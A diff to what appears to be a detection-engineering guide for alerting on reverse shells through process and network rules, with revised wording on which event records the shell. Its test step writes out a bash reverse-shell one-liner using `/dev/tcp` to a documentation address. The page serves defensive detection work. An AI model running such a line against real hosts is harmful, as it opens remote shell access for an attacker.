@@ -6,7 +6,9 @@ badges: ["process_creation", "network_connection", "T1059.004", "filters"]
 attack: ["T1059.004", "T1059.006"]
 ---
 
-If a shell on a web server opens an outbound connection, the process log may give you little to go on. Use a network rule alongside the command-line rule to cover cases where the shell handles the connection itself.
+A reverse shell gives someone a way to send commands to a server over a connection that the server opens. You may find the command that set it up in a process creation event, but that depends on whether another program passed the text to the shell.
+
+If the running shell handled the connection itself, your best evidence may be the network event. Comparing those two records will help you decide which rule you expect to match in each test.
 
 > [!TIP] Page summary
 > - Alert on a shell process opening an outbound connection. It catches every `/dev/tcp` trick whatever the syntax, and shells have almost no other reason to open sockets.
@@ -242,7 +244,7 @@ To test, send a shell to an address with no host behind it. `timeout` ends it af
 timeout 3 bash -c 'bash -i >& /dev/tcp/192.0.2.10/4444 0>&1'
 ```
 
-The process rule should alert on the `/dev/tcp/` command line. The network rule alerts too if your sensor records attempts as well as completed connections.
+Check the process event for the `/dev/tcp/` command line first. You should see a match even though the connection failed. Whether the network rule also alerts depends on your sensor. Some record attempts while others record only completed connections.
 
 ## Recordings in Labs
 
